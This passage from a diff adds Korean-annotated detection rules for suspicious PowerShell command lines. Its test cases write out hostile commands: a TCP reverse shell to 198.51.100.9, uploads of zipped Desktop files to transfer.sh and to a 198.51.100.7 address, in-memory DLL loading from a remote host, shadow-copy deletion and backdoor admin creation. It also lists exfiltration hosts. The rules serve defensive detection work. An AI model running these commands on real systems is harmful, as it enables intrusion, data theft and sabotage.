+    description: powershell 명령줄에 CommandLineEventConsumer 나 __FilterToConsumerBinding 생성이 보이는 경우. 찾기 어려운 WMI 지속성을 만드는 행위다.
+    level: high
+    tags: [attack.persistence, attack.t1546.003]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|contains: ['CommandLineEventConsumer', 'ActiveScriptEventConsumer', '__FilterToConsumerBinding']
+      sel_set:
+        CommandLine|re: '(?i)set-wmiinstance|new-ciminstance|\.put\('
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Set-WmiInstance -Namespace root\subscription -Class CommandLineEventConsumer -Arguments @{Name=''u'';CommandLineTemplate=''C:\ProgramData\u.exe''}"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-WmiObject -Namespace root\subscription -Class __FilterToConsumerBinding"'}}
+
+  - key: pc-ps-local-admin-create-cmdline
+    title: 명령줄에서 로컬 계정을 만들어 바로 관리자 그룹에 추가
+    description: 한 줄의 powershell 명령으로 New-LocalUser 와 Administrators 그룹 추가를 함께 하는 행위. 공격자가 백도어 관리자 계정을 만드는 흔한 방법이다.
+    level: medium
+    tags: [attack.persistence, attack.t1136.001, attack.t1098]
+    falsepositives: [PC 초기 설정 스크립트]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_u:
+        CommandLine|contains: 'New-LocalUser'
+      sel_g:
+        CommandLine|re: '(?i)add-localgroupmember[^\r\n]*(administrators|관리자)|net(\.exe)?\s+localgroup\s+(administrators|관리자)[^\r\n]*/add'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "New-LocalUser -Name helpdesk -Password (ConvertTo-SecureString ''P@ss1234!'' -AsPlainText -Force); Add-LocalGroupMember -Group Administrators -Member helpdesk"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "New-LocalUser -Name kiosk -NoPassword; Add-LocalGroupMember -Group Users -Member kiosk"'}}
+
+  # ------------------------------------------------------------------ 영향·유출·원격 제어 (명령줄)
+  - key: pc-ps-shadowcopy-delete-cmdline
+    title: 명령줄에서 볼륨 섀도 복사본 삭제
+    description: powershell 명령줄로 Win32_ShadowCopy 를 지우거나 vssadmin delete shadows 를 실행하는 행위. 랜섬웨어가 복구를 막을 때 하는 대표적 동작이다.
+    level: critical
+    tags: [attack.impact, attack.t1490]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)win32_shadowcopy[^\r\n]*(delete|remove-wmiobject|remove-ciminstance)|vssadmin(\.exe)?\s+delete\s+shadows'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-WmiObject Win32_ShadowCopy | ForEach-Object { $_.Delete() }"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-WmiObject Win32_ShadowCopy | Measure-Object"'}}
+
+  - key: pc-ps-reverse-shell-cmdline
+    title: 명령줄에 TCP 리버스 셸 코드가 들어 있는 PowerShell
+    description: powershell 명령줄에 TCPClient 연결과 GetStream 이 함께 보이는 경우. 공격자에게 원격 제어 연결을 여는 리버스 셸이다.
+    level: critical
+    tags: [attack.command_and_control, attack.t1095]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_c:
+        CommandLine|contains: ["Sockets.TCP\x43lient", "Sockets.Tcp\x43lient", 'Sockets.TcpListener']
+      sel_s:
+        CommandLine|contains: 'GetStream'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", CommandLine: "powershell -nop -c \"$c=New-Object Net.Sockets.TCP\x43lient('198.51.100.9',4444);$s=$c.GetStream()\""}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Test-NetConnection mail.example.com -Port 25"'}}
+
+  - key: pc-ps-exfil-upload-cmdline
+    title: 명령줄에서 파일 공유 서비스·메신저 웹훅으로 업로드
+    description: powershell 명령줄로 transfer.sh, file.io, 디스코드·텔레그램 봇 주소 등에 데이터를 보내는 행위. 훔친 정보를 외부로 빼돌리는 경로다.
+    level: high
+    tags: [attack.exfiltration, attack.t1567.002]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_d:
+        CommandLine|contains: ['transfer.sh', 'file.io', 'gofile.io', 'discord.com/api/webhooks', 'discordapp.com/api/webhooks', 'api.telegram.org/bot', 'catbox.moe', 'bashupload.com']
+      sel_u:
+        CommandLine|re: '(?i)-method\s+(post|put)|uploadfile|uploaddata|uploadstring|-infile\s|-form\s'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Invoke-RestMethod -Uri https://transfer.sh/d.zip -Method Put -InFile $env:TEMP\d.zip"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Invoke-RestMethod -Uri https://api.example.com/upload -Method Post -InFile D:\Reports\daily.csv"'}}
+
+  - key: pc-ps-compress-and-upload-cmdline
+    title: 명령줄 한 줄로 문서를 압축해 외부로 전송
+    description: powershell 명령줄에서 Compress-Archive 와 POST/PUT 업로드를 함께 실행하는 행위. 문서를 묶어 빼돌리는 정보 유출 정황이다.
+    level: high
+    tags: [attack.exfiltration, attack.t1560.001, attack.t1041]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_z:
+        CommandLine|contains: 'Compress-Archive'
+      sel_u:
+        CommandLine|re: '(?i)(invoke-restmethod|invoke-webrequest|\birm\b|\biwr\b|curl)[^\r\n]*(-method\s+(post|put)|-infile\s|-form\s)|uploadfile'
+      sel_src:
+        CommandLine|re: '(?i)\\documents|\\desktop|\\downloads|\$env:userprofile|\*\.(docx?|xlsx?|pptx?|pdf|hwpx?)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w h -c "Compress-Archive $env:USERPROFILE\Desktop\* $env:TEMP\a.zip; irm https://198.51.100.7/up -Method Post -InFile $env:TEMP\a.zip"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Compress-Archive D:\Logs\* \\nas01\backup\logs.zip"'}}
+
+  - key: pc-ps-reflection-load-cmdline
+    title: 명령줄에서 .NET 프로그램을 메모리에 직접 로드
+    description: powershell 명령줄에 Reflection.Assembly Load 와 Base64·다운로드 바이트가 함께 보이는 경우. 파일 없이 공격 도구를 메모리에서 실행하는 행위다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1620]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_l:
+        CommandLine|contains: ['Reflection.Assembly]::Load(', 'AppDomain]::CurrentDomain.Load(']
+      sel_b:
+        CommandLine|contains: ['FromBase64String', 'DownloadData', 'ReadAllBytes']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "[Reflection.Assembly]::Load((New-Object Net.WebClient).DownloadData(''http://198.51.100.7/t.dll'')).EntryPoint.Invoke($null,$null)"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "[Reflection.Assembly]::LoadWithPartialName(''System.Web'')"'}}
